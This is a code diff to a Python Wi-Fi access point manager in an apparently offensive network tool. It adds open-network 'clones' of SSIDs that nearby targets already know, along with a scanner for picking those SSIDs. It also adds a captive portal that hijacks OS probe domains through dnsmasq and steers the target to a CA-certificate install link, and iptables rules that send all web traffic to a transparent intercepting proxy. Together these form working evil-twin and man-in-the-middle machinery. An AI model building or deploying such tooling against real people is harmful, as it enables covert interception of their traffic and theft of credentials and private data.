@@ -44,6 +44,7 @@ import tempfile
 from pathlib import Path
 
 from core.proc import check_output_hidden, run_hidden
+from modules.captive_portal import PROBE_HOSTS, CaptivePortal
 
 logger = logging.getLogger(__name__)
 
@@ -213,10 +214,18 @@ class WiFiAPManager:
         ssid: str = _SSID,
         passphrase: str = _PASSPHRASE,
         allowed_macs: list[str] | None = None,
+        open_network: bool = False,
+        captive_portal: bool = True,
     ):
         try:
             self.ssid = validate_ssid(ssid)
-            self.passphrase = validate_passphrase(passphrase)
+            self.open_network = bool(open_network)
+            # An open AP has no passphrase to validate. A closed one must have
+            # a real WPA key: hostapd would otherwise start an open network
+            # that the UI did not ask for.
+            self.passphrase = (
+                "" if self.open_network else validate_passphrase(passphrase)
+            )
             self.allowed_macs = (
                 None if allowed_macs is None else validate_mac_list(allowed_macs)
             )
@@ -243,6 +252,8 @@ class WiFiAPManager:
         self._route_localnet_path: Path | None = None
         self._route_localnet_before: str = "0"
         self._nat_rules: list[list[str]] = []
+        self.captive_portal = bool(captive_portal)
+        self._portal: CaptivePortal | None = None
 
     @property
     def subnet(self) -> str:
@@ -256,6 +267,27 @@ class WiFiAPManager:
     def dhcp_range(self) -> str:
         return self._dhcp_range
 
+    @property
+    def portal_url(self) -> str | None:
+        """Sign-in page the AP client opens, or None when the portal is off."""
+        if self._portal is not None and self._portal.running:
+            return self._portal.url
+        return None
+
+    def _start_portal(self) -> bool:
+        """Serve the sign-in page on the AP gateway. Best effort."""
+        if not self.captive_portal:
+            return False
+        portal = CaptivePortal(gateway=self._gateway, ssid=self.ssid)
+        if not portal.start():
+            return False
+        self._portal = portal
+        return True
+
+    def _stop_portal(self) -> None:
+        if self._portal is not None:
+            self._portal.stop()
+            self._portal = None
     async def start(self) -> dict:
         """Start the AP. Returns status dict. Raises WiFiAPError on failure."""
         sys_platform = _platform()
@@ -274,6 +306,7 @@ class WiFiAPManager:
         self._running = False
         was_started = self._started
         self._started = False
+        self._stop_portal()
         if self._proc:
             try:
                 self._proc.terminate()
@@ -457,7 +490,10 @@ class WiFiAPManager:
                     f"Could not enable route_localnet on {iface}: {e}"
                 ) from e
 
-            self._nat_rules = self._nat_commands(iface, uplink, self._subnet)
+            self._nat_rules = self._nat_commands(
+                iface, uplink, self._subnet,
+                captive_portal=self.captive_portal, gateway=self._gateway,
+            )
             for rule in self._nat_rules:
                 subprocess.run(
                     rule, shell=False, check=True, timeout=10,
@@ -487,17 +523,22 @@ class WiFiAPManager:
                 raise WiFiAPError(
                     "dnsmasq exited immediately; UDP/53 or UDP/67 may be in use"
                 )
+            portal_ready = self._start_portal()
             self._running = True
             return {
                 "status": "ok",
                 "mode": "wifi-ap",
                 "ssid": self.ssid,
+                "open_network": self.open_network,
                 "gateway": self._gateway,
                 "subnet": self._subnet,
                 "dhcp_range": self._dhcp_range,
+                "captive_portal": self.portal_url,
+                "captive_portal_ready": portal_ready,
                 "note": f"Target joins '{self.ssid}' — no spoofing. "
                 "HTTP/HTTPS is redirected to the transparent proxy "
-                "automatically.",
+                "automatically. A device that saved this SSID joins on its "
+                "own; a new SSID always needs one manual selection.",
             }
         except Exception as e:
             await self.stop()
@@ -523,15 +564,15 @@ class WiFiAPManager:
             lines.append(
                 f"accept_mac_file={self._accept_file or self._default_accept_file()}"
             )
-        lines += [
-            "auth_algs=1",
-            "ignore_broadcast_ssid=0",
-            "wpa=2",
-            f"wpa_passphrase={self.passphrase}",
-            "wpa_key_mgmt=WPA-PSK",
-            "wpa_pairwise=TKIP",
-            "rsn_pairwise=CCMP",
-        ]
+        lines += ["auth_algs=1", "ignore_broadcast_ssid=0"]
+        if not self.open_network:
+            lines += [
+                "wpa=2",
+                f"wpa_passphrase={self.passphrase}",
+                "wpa_key_mgmt=WPA-PSK",
+                "wpa_pairwise=TKIP",
+                "rsn_pairwise=CCMP",
+            ]
         return "\n".join(lines) + "\n"
 
     def _dnsmasq_config(self, iface: str) -> str:
@@ -552,6 +593,13 @@ class WiFiAPManager:
         if self.allowed_macs is not None:
             lines.append("dhcp-ignore=tag:!known")
             lines += [f"dhcp-host={mac}" for mac in self.allowed_macs]
+        if self.captive_portal:
+            # Point the OS captive-portal probes at the gateway. Only these
+            # names are hijacked: normal DNS keeps working, and normal HTTP/HTTPS
+            # still goes through the transparent proxy.
+            lines += [
+                f"address=/{host}/{self._gateway}" for host in sorted(PROBE_HOSTS)
+            ]
         return "\n".join(lines) + "\n"
 
     def _dnsmasq_command(self) -> list[str]:
@@ -573,6 +621,11 @@ class WiFiAPManager:
                 "A target-scoped AP needs hostapd MAC filtering, which the "
                 "Windows hosted-network API does not expose. Use Linux."
             )
+        if self.open_network:
+            raise WiFiAPError(
+                "An open AP needs hostapd, which the Windows hosted-network "
+                "API does not expose. Use Linux for an open network clone."
+            )
         try:
             # Set the SSID/passphrase and start
             # Argument list + shell=False: an SSID can no longer break out of
@@ -589,13 +642,20 @@ class WiFiAPManager:
                 ["netsh", "wlan", "start", "hostednetwork"],
                 shell=False, check=True, timeout=15, capture_output=True,
             )
+            # Windows ICS always uses 192.168.137.1. The portal is best effort:
+            # ICS may still be disabled, and then there is no address to bind.
+            self._gateway = "192.168.137.1"
+            portal_ready = self._start_portal()
             self._running = True
             return {
                 "status": "ok",
                 "mode": "wifi-ap",
                 "ssid": self.ssid,
+                "open_network": self.open_network,
                 "gateway": "192.168.137.1",  # Windows default ICS gateway
                 "dhcp_range": "192.168.137.10-192.168.137.100",
+                "captive_portal": self.portal_url,
+                "captive_portal_ready": portal_ready,
                 "note": f"Target connects to '{self.ssid}'. Windows Internet "
                 "Connection Sharing (ICS) must be enabled on the WiFi adapter "
                 "(Control Panel > Network > Adapter > Sharing).",
@@ -620,6 +680,8 @@ class WiFiAPManager:
         uplink: str,
         subnet: str,
         proxy_port: int | None = None,
+        captive_portal: bool = False,
+        gateway: str | None = None,
     ) -> list[list[str]]:
         """NAT, forwarding, redirect and QUIC rules for the AP subnet."""
         if proxy_port is None:
@@ -629,6 +691,18 @@ class WiFiAPManager:
 
             proxy_port = TRANSPARENT_PORT
         redirect = str(proxy_port)
+        portal_rules: list[list[str]] = []
+        if captive_portal:
+            portal_ip = gateway or _gateway_for(subnet)
+            # The portal listens on the gateway itself. Without these ACCEPTs
+            # the DNAT below would send the sign-in page to the proxy, and the
+            # target would never see the CA install link.
+            portal_rules = [
+                ["iptables", "-t", "nat", "-A", "PREROUTING", "-i", ap_iface,
+                 "-d", portal_ip, "-p", "tcp", "--dport", "80", "-j", "ACCEPT"],
+                ["iptables", "-A", "INPUT", "-i", ap_iface, "-p", "tcp",
+                 "--dport", "80", "-j", "ACCEPT"],
+            ]
         return [
             # Masquerade AP traffic that leaves through the uplink. The old
             # "! -o uplink" form did the opposite: it NATed every other route
@@ -651,6 +725,9 @@ class WiFiAPManager:
             # not FORWARD. A default-deny INPUT (ufw) would drop it.
             ["iptables", "-A", "INPUT", "-i", ap_iface, "-p", "tcp",
              "--dport", redirect, "-j", "ACCEPT"],
+            # Keep the gateway's own port 80 local (captive portal) before the
+            # catch-all DNAT below. Empty list when the portal is disabled.
+            *portal_rules,
             # DNAT to loopback: the proxy keeps listening on 127.0.0.1, and
             # SO_ORIGINAL_DST gives it the destination the client asked for.
             ["iptables", "-t", "nat", "-A", "PREROUTING", "-i", ap_iface,
@@ -667,13 +744,17 @@ class WiFiAPManager:
         uplink: str,
         subnet: str = _SUBNET,
         proxy_port: int | None = None,
+        captive_portal: bool = False,
+        gateway: str | None = None,
     ) -> list[list[str]]:
         """Backward-compatible wrapper around :meth:`_net_commands`.
 
         ``proxy_port`` is only used by the network-namespace test, which needs
         a free port; the product always uses TRANSPARENT_PORT.
         """
-        return WiFiAPManager._net_commands(ap_iface, uplink, subnet, proxy_port)
+        return WiFiAPManager._net_commands(
+            ap_iface, uplink, subnet, proxy_port, captive_portal, gateway
+        )
 
     @staticmethod
     def _find_uplink_iface() -> str | None:
@@ -760,3 +841,144 @@ class WiFiAPManager:
             "No free /24 subnet found for the AP: every candidate overlaps "
             "an interface on this host."
         )
+
+
+def _signal_percent(dbm: float | None) -> int | None:
+    """Normalise dBm to 0-100 so Linux and Windows entries compare."""
+    if dbm is None:
+        return None
+    return max(0, min(100, int(2 * (dbm + 100))))
+
+
+def _security_from_text(text: str) -> str:
+    upper = text.upper()
+    if "SAE" in upper or "WPA3" in upper:
+        return "wpa3"
+    if "WPA2" in upper or "RSN" in upper:
+        return "wpa2"
+    if "WPA" in upper:
+        return "wpa"
+    if "WEP" in upper:
+        return "wep"
+    return "open"
+
+
+def parse_iw_scan(text: str) -> list[dict]:
+    """Parse ``iw dev <iface> scan`` into a small network list.
+
+    Pure function: the parser is unit-tested without a WiFi card.
+    """
+    networks: dict[str, dict] = {}
+    for block in re.split(r"\n(?=BSS )", text):
+        if not block.lstrip().startswith("BSS "):
+            continue
+        ssid = None
+        dbm = None
+        for line in block.splitlines():
+            stripped = line.strip()
+            if stripped.startswith("SSID:"):
+                ssid = stripped[len("SSID:"):].strip()
+            elif stripped.startswith("signal:"):
+                match = re.search(r"(-?\d+(?:\.\d+)?)", stripped)
+                if match:
+                    dbm = float(match.group(1))
+        if not ssid or ssid.startswith("\\x00"):
+            continue
+        security = _security_from_text(block)
+        entry = {
+            "ssid": ssid,
+            "security": security,
+            "signal": _signal_percent(dbm),
+        }
+        previous = networks.get(ssid)
+        if previous is None or (entry["signal"] or 0) > (previous["signal"] or 0):
+            networks[ssid] = entry
+    return sorted(networks.values(), key=lambda n: n["signal"] or 0, reverse=True)
+
+
+def parse_netsh_networks(text: str) -> list[dict]:
+    """Parse ``netsh wlan show networks mode=bssid`` (localized-safe keys)."""
+    networks: dict[str, dict] = {}
+    current: dict | None = None
+    for line in text.splitlines():
+        stripped = line.strip()
+        if stripped.upper().startswith("SSID ") and ":" in stripped:
+            name = stripped.split(":", 1)[1].strip()
+            if not name:
+                current = None
+                continue
+            current = {"ssid": name, "security": "open", "signal": None}
+            networks[name] = current
+            continue
+        if current is None or ":" not in stripped:
+            continue
+        key, value = stripped.split(":", 1)
+        key = key.strip().lower()
+        value = value.strip()
+        if key in ("authentication", "autenticazione"):
+            current["security"] = _security_from_text(value)
+        elif key in ("signal", "segnale"):
+            match = re.search(r"(\d+)", value)
+            if match:
+                current["signal"] = max(0, min(100, int(match.group(1))))
+    return sorted(
+        (n for n in networks.values() if n["ssid"]),
+        key=lambda n: n["signal"] or 0,
+        reverse=True,
+    )
+
+
+def scan_visible_networks() -> dict:
+    """List nearby SSIDs so the operator can clone one the target knows.
+
+    A device only joins a network it already saved. The scan gives the
+    operator the SSID (and its security type) to clone; Nyx never joins or
+    connects to those networks itself.
+    """
+    sys_platform = _platform()
+    if sys_platform == "linux":
+        iface = WiFiAPManager._find_wifi_iface_linux()
+        if not iface:
+            return {
+                "networks": [],
+                "interface": None,
+                "error": "No WiFi interface found on this host",
+            }
+        try:
+            out = check_output_hidden(
+                ["iw", "dev", iface, "scan"], shell=False, timeout=20,
+                stderr=subprocess.DEVNULL,
+            ).decode("utf-8", errors="replace")
+        except Exception as e:
+            return {
+                "networks": [],
+                "interface": iface,
+                "error": f"WiFi scan failed: {e}",
+            }
+        return {
+            "networks": parse_iw_scan(out),
+            "interface": iface,
+            "error": None,
+        }
+    if sys_platform == "windows":
+        try:
+            out = check_output_hidden(
+                ["netsh", "wlan", "show", "networks", "mode=bssid"],
+                shell=False, timeout=20, stderr=subprocess.DEVNULL,
+            ).decode("utf-8", errors="replace")
+        except Exception as e:
+            return {
+                "networks": [],
+                "interface": None,
+                "error": f"WiFi scan failed: {e}",
+            }
+        return {
+            "networks": parse_netsh_networks(out),
+            "interface": None,
+            "error": None,
+        }
+    return {
+        "networks": [],
+        "interface": None,
+        "error": f"WiFi scan is not supported on {sys_platform}",
+    }
